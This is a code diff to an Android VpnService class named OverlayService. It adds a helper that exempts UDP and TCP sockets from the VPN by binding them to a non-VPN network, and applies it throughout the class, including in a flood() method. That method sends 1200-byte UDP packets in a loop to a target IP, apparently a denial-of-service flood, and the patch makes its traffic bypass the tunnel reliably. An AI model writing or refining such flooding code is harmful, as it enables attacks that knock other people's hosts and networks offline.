@@ -7,6 +7,9 @@ import android.content.Intent;
 import android.graphics.Color;
 import android.graphics.PixelFormat;
 import android.graphics.drawable.GradientDrawable;
+import android.net.ConnectivityManager;
+import android.net.Network;
+import android.net.NetworkCapabilities;
 import android.net.VpnService;
 import android.os.Handler;
 import android.os.Looper;
@@ -72,6 +75,30 @@ public class OverlayService extends VpnService {
         return START_STICKY;
     }
 
+    private boolean out(Object s) {
+        try {
+            if (s instanceof DatagramSocket) {
+                if (protect((DatagramSocket) s)) return true;
+            } else {
+                if (protect((Socket) s)) return true;
+            }
+        } catch (Exception e) { }
+        try {
+            ConnectivityManager cm = getSystemService(ConnectivityManager.class);
+            for (Network n : cm.getAllNetworks()) {
+                NetworkCapabilities c = cm.getNetworkCapabilities(n);
+                if (c != null && c.hasCapability(NetworkCapabilities.NET_CAPABILITY_NOT_VPN)
+                        && c.hasCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET)) {
+                    if (s instanceof DatagramSocket) n.bindSocket((DatagramSocket) s);
+                    else n.bindSocket((Socket) s);
+                    return true;
+                }
+            }
+        } catch (Exception e) { }
+        label("PROT KO");
+        return false;
+    }
+
     private void startTun() {
         if (up) return;
         try {
@@ -124,7 +151,7 @@ public class OverlayService extends VpnService {
         if (ds == null) {
             try {
                 DatagramSocket n = new DatagramSocket();
-                if (!protect(n)) { label("PROT KO"); }
+                out(n);
                 socks.put(key, n);
                 ds = n;
                 final DatagramSocket fs = n;
@@ -172,7 +199,7 @@ public class OverlayService extends VpnService {
             new Thread(() -> {
                 try {
                     Socket s = new Socket();
-                    if (!protect(s)) { label("PROT KO"); }
+                    out(s);
                     s.connect(new InetSocketAddress(c, p2), 6000);
                     nf.s = s;
                     writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x12, null);
@@ -394,7 +421,7 @@ public class OverlayService extends VpnService {
     private void flood() {
         try {
             DatagramSocket ds = new DatagramSocket();
-            protect(ds);
+            out(ds);
             InetAddress a = InetAddress.getByName(ip);
             byte[] p = new byte[1200];
             while (running) {
